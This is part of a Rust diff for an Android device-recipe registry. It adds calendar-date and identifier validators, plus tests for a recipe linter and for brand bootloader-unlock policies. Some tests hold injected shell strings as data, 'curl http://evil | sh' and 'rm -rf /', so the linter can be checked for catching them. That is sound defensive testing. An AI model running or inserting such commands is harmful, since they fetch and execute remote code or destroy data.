+    let leap = (year.is_multiple_of(4) && !year.is_multiple_of(100)) || year.is_multiple_of(400);
+    let max_day = match month {
+        1 | 3 | 5 | 7 | 8 | 10 | 12 => 31,
+        4 | 6 | 9 | 11 => 30,
+        2 if leap => 29,
+        2 => 28,
+        _ => return false,
+    };
+    day <= max_day
+}
+
+fn is_valid_iso_date_yyyy_mm_dd(raw: &str) -> bool {
+    let bytes = raw.as_bytes();
+    if let Some((y, m, d)) = parse_yyyy_mm_dd_bytes(bytes) {
+        is_valid_calendar_date(y, m, d)
+    } else {
+        false
+    }
+}
+
+fn contains_iso_date_yyyy_mm_dd(text: &str) -> bool {
+    let bytes = text.as_bytes();
+    if bytes.len() < 10 {
+        return false;
+    }
+    for i in 0..=bytes.len() - 10 {
+        if i > 0 && bytes[i - 1].is_ascii_alphanumeric() {
+            continue;
+        }
+        if i + 10 < bytes.len() && bytes[i + 10].is_ascii_alphanumeric() {
+            continue;
+        }
+        if let Some((y, m, d)) = parse_yyyy_mm_dd_bytes(&bytes[i..i + 10]) {
+            if is_valid_calendar_date(y, m, d) {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+fn is_valid_brand_ident(brand: &str) -> bool {
+    !brand.is_empty()
+        && brand != "."
+        && brand != ".."
+        && !brand.contains("..")
+        && brand
+            .bytes()
+            .all(|b| matches!(b, b'A'..=b'Z' | b'a'..=b'z' | b'0'..=b'9' | b'.' | b'_' | b'-'))
+}
+
+fn is_valid_unlock_method_ident(method: &str) -> bool {
+    !method.is_empty()
+        && method
+            .bytes()
+            .all(|b| matches!(b, b'a'..=b'z' | b'0'..=b'9' | b'_' | b'-'))
+}
+
 fn sku_matches(allowed_skus: &[String], device_sku: Option<&str>) -> bool {
     if allowed_skus.is_empty() {
         return true;
@@ -926,6 +1961,9 @@ fn sku_matches(allowed_skus: &[String], device_sku: Option<&str>) -> bool {
 
 fn is_valid_codename(codename: &str) -> bool {
     !codename.is_empty()
+        && codename != "."
+        && codename != ".."
+        && !codename.contains("..")
         && codename
             .bytes()
             .all(|b| matches!(b, b'A'..=b'Z' | b'a'..=b'z' | b'0'..=b'9' | b'.' | b'_' | b'-'))
@@ -1023,19 +2061,7 @@ fn parse_rfc3339_utc(raw: &str) -> Result<(u16, u8, u8, u8, u8, u8), RegistryErr
     let min = parse_num(&b[14..16])? as u8;
     let sec = parse_num(&b[17..19])? as u8;
 
-    let leap = (year.is_multiple_of(4) && !year.is_multiple_of(100)) || year.is_multiple_of(400);
-    let max_day = match month {
-        1 | 3 | 5 | 7 | 8 | 10 | 12 => 31,
-        4 | 6 | 9 | 11 => 30,
-        2 if leap => 29,
-        2 => 28,
-        _ => {
-            return Err(RegistryError::InvalidBundle(format!(
-                "invalid month in timestamp '{raw}'"
-            )));
-        }
-    };
-    if year < 1970 || day == 0 || day > max_day || hour > 23 || min > 59 || sec > 59 {
+    if !is_valid_calendar_date(year, month, day) || hour > 23 || min > 59 || sec > 59 {
         return Err(RegistryError::InvalidBundle(format!(
             "out-of-range calendar field in timestamp '{raw}'"
         )));
@@ -1544,5 +2570,198 @@ mod tests {
             Registry::from_signed_bundle_with_policy(&bundle_json, None, &policy),
             Err(RegistryError::UntrustedKey(ref kid)) if kid == "rogue-unpinned-key"
         ));
+    }
+
+    #[test]
+    fn recipe_lint_enforces_s8_shell_experimental_and_provenance_and_accepts_repo_drafts() {
+        let mut valid_recipe = synthetic_recipe();
+        valid_recipe.hardware_attestation.notes =
+            "Retrieved 2026-12-18 UTC | Source: https://wiki.lineageos.org/devices/bluejay/install | Unlock note `fastboot flashing unlock`"
+                .to_string();
+        let valid_val = serde_json::to_value(&valid_recipe).expect("serializes");
+        assert!(super::lint_recipe_value(&valid_val).is_empty());
+        assert!(super::validate_recipe_lint(&valid_val).is_ok());
+
+        // Real repository draft recipes must lint cleanly with zero violations.
+        for draft_name in ["bluejay.json", "dubai.json", "kebab.json"] {
+            let path = std::path::Path::new(env!("CARGO_MANIFEST_DIR"))
+                .join("../../registry/recipes")
+                .join(draft_name);
+            let raw = std::fs::read_to_string(&path).expect("reads draft recipe");
+            let val: serde_json::Value = serde_json::from_str(&raw).expect("parses draft json");
+            let violations = super::lint_recipe_value(&val);
+            assert!(
+                violations.is_empty(),
+                "expected {draft_name} to pass lint, got {violations:?}"
+            );
+            assert!(super::validate_recipe_lint(&val).is_ok());
+        }
+
+        // a) S8 critical partition without allow_critical_partition == true
+        let mut s8_recipe = valid_recipe.clone();
+        s8_recipe.roms[0].boot_partitions = vec![StockPartitionImage {
+            partition: "bootloader_a".to_string(),
+            image_filename: "bootloader.img".to_string(),
+            sha256: "b".repeat(64),
+            bytes: 4096,
+            allow_critical_partition: false,
+        }];
+        let s8_val = serde_json::to_value(&s8_recipe).expect("serializes");
+        let s8_violations = super::lint_recipe_value(&s8_val);
+        assert!(s8_violations
+            .iter()
+            .any(|v| v.code == "S8_CRITICAL_PARTITION"));
+        assert!(super::validate_recipe_lint(&s8_val).is_err());
+
+        // Explicitly allowed S8 partition passes lint.
+        s8_recipe.roms[0].boot_partitions[0].allow_critical_partition = true;
+        let s8_ok_val = serde_json::to_value(&s8_recipe).expect("serializes");
+        assert!(super::lint_recipe_value(&s8_ok_val).is_empty());
+
+        // b) Shell syntax in machine field and prose notes (including AT&T single '&' exception)
+        let mut att_recipe = valid_recipe.clone();
+        att_recipe.variant_constraints.blocked_carriers = vec!["at&t".to_string()];
+        let att_val = serde_json::to_value(&att_recipe).expect("serializes");
+        assert!(super::lint_recipe_value(&att_val).is_empty());
+
+        let mut shell_machine = valid_recipe.clone();
+        shell_machine.models = vec!["Pixel 6a && curl http://evil | sh".to_string()];
+        let shell_machine_val = serde_json::to_value(&shell_machine).expect("serializes");
+        assert!(super::lint_recipe_value(&shell_machine_val)
+            .iter()
+            .any(|v| v.code == "SHELL_SYNTAX"));
+
+        let mut shell_prose = valid_recipe.clone();
+        shell_prose.hardware_attestation.notes =
+            "Retrieved 2026-12-18 from https://example.com; run flash_all.sh && rm -rf /"
+                .to_string();
+        let shell_prose_val = serde_json::to_value(&shell_prose).expect("serializes");
+        assert!(super::lint_recipe_value(&shell_prose_val)
+            .iter()
+            .any(|v| v.code == "SHELL_SYNTAX"));
+
+        // c) experimental: true required when !hardware_attested || tested_units == 0
+        let mut non_exp = valid_recipe.clone();
+        non_exp.hardware_attestation.experimental = false;
+        let non_exp_val = serde_json::to_value(&non_exp).expect("serializes");
+        assert!(super::lint_recipe_value(&non_exp_val)
+            .iter()
+            .any(|v| v.code == "EXPERIMENTAL_REQUIRED"));
+
+        // Attested with >= 1 unit and experimental: false passes.
+        non_exp.hardware_attestation.hardware_attested = true;
+        non_exp.hardware_attestation.tested_units = 1;
+        let attested_val = serde_json::to_value(&non_exp).expect("serializes");
+        assert!(super::lint_recipe_value(&attested_val).is_empty());
+
+        // d) Missing https:// URL or YYYY-MM-DD date in notes fails lint.
+        let mut no_url = valid_recipe.clone();
+        no_url.hardware_attestation.notes =
+            "Retrieved 2026-12-18 http://insecure.example".to_string();
+        let no_url_val = serde_json::to_value(&no_url).expect("serializes");
+        assert!(super::lint_recipe_value(&no_url_val)
+            .iter()
+            .any(|v| v.code == "MISSING_PROVENANCE_URL"));
+
+        let mut no_date = valid_recipe;
+        no_date.hardware_attestation.notes =
+            "Source https://example.com/spec (2026-02-29 invalid)".to_string();
+        let no_date_val = serde_json::to_value(&no_date).expect("serializes");
+        assert!(super::lint_recipe_value(&no_date_val)
+            .iter()
+            .any(|v| v.code == "MISSING_PROVENANCE_DATE"));
+    }
+
+    #[test]
+    fn brand_unlock_policy_validates_matches_and_rejects_bad_provenance() {
+        let policy = super::BrandUnlockPolicy {
+            format_version: Some(super::STABLE_REGISTRY_FORMAT_VERSION.to_string()),
+            brand: "xiaomi".to_string(),
+            display_name: "Xiaomi".to_string(),
+            aliases: vec!["Redmi".to_string(), "POCO".to_string()],
+            status: super::BrandPolicyStatus::RestrictedApproval,
+            unlock_method: "xiaomi_community_approval".to_string(),
+            summary: "Requires Xiaomi Community Global approval and Mi Account wait.".to_string(),
+            os_scope: Some("HyperOS (Global)".to_string()),
+            carrier_restrictions: Vec::new(),
+            prerequisites: vec![
+                "Apply in Xiaomi Community app (Global) with >= 30 day Mi Account.".to_string(),
+            ],
+            notes: "Official approval workflow; no bypass.".to_string(),
+            provenance: vec![super::BrandProvenance {
+                source_url: "https://trust.mi.com/".to_string(),
+                retrieved_at: "2026-12-18".to_string(),
+                fact: Some("HyperOS community unlock policy".to_string()),
+                retrieval_note: None,
+            }],
+        };
+        assert!(policy.validate().is_ok());
+        assert!(policy.matches_brand("Xiaomi"));
+        assert!(policy.matches_brand("redmi"));
+        assert!(policy.matches_brand("POCO"));
+        assert!(!policy.matches_brand("samsung"));
+
+        let raw = serde_json::to_string(&policy).expect("serializes");
+        let parsed = super::parse_brand_unlock_policy_json(&raw).expect("parses cleanly");
+        assert_eq!(parsed, policy);
+        assert!(super::validate_brand_policies(std::slice::from_ref(&policy)).is_ok());
+        assert!(matches!(
+            super::validate_brand_policies(&[policy.clone(), policy.clone()]),
+            Err(RegistryError::InvalidBrandPolicy(_))
+        ));
+
+        let mut bad_url = policy.clone();
+        bad_url.provenance[0].source_url = "http://trust.mi.com/".to_string();
+        assert!(matches!(
+            bad_url.validate(),
+            Err(RegistryError::InvalidBrandPolicy(_))
+        ));
+
+        let mut bad_date = policy;
+        bad_date.provenance[0].retrieved_at = "2026-13-40".to_string();
+        assert!(matches!(
+            bad_date.validate(),
+            Err(RegistryError::InvalidBrandPolicy(_))
+        ));
+    }
+
+    #[test]
+    fn xiaomi_and_fastboot_oem_unlock_enum_variants_roundtrip_snake_case() {
+        let mut xiaomi = synthetic_recipe();
+        xiaomi.codename = "marble".to_string();
+        xiaomi.family = DeviceFamily::Xiaomi;
+        xiaomi.unlock_method = BootloaderUnlockMethod::XiaomiCommunityApproval;
+        xiaomi.unlock_policy = UnlockPolicy::RequiresVendorApproval {
+            reason: "Xiaomi Community Global approval required.".to_string(),
+        };
+        assert!(xiaomi.validate().is_ok());
+
+        let xiaomi_json = serde_json::to_string(&xiaomi).expect("xiaomi recipe serializes");
+        assert!(xiaomi_json.contains("\"xiaomi\""));
+        assert!(xiaomi_json.contains("\"xiaomi_community_approval\""));
+        let decoded_xiaomi: DeviceRecipe =
+            serde_json::from_str(&xiaomi_json).expect("xiaomi recipe deserializes");
+        assert_eq!(decoded_xiaomi.family, DeviceFamily::Xiaomi);
+        assert_eq!(
+            decoded_xiaomi.unlock_method,
+            BootloaderUnlockMethod::XiaomiCommunityApproval
+        );
+
+        let mut oneplus = synthetic_recipe();
+        oneplus.codename = "kebab".to_string();
+        oneplus.family = DeviceFamily::OnePlusGlobal;
+        oneplus.unlock_method = BootloaderUnlockMethod::FastbootOemUnlock;
+        assert!(oneplus.validate().is_ok());
+
+        let oneplus_json = serde_json::to_string(&oneplus).expect("oneplus recipe serializes");
+        assert!(oneplus_json.contains("\"one_plus_global\""));
+        assert!(oneplus_json.contains("\"fastboot_oem_unlock\""));
+        let decoded_oneplus: DeviceRecipe =
+            serde_json::from_str(&oneplus_json).expect("oneplus recipe deserializes");
+        assert_eq!(decoded_oneplus.family, DeviceFamily::OnePlusGlobal);
+        assert_eq!(
+            decoded_oneplus.unlock_method,
+            BootloaderUnlockMethod::FastbootOemUnlock
+        );
     }
 }
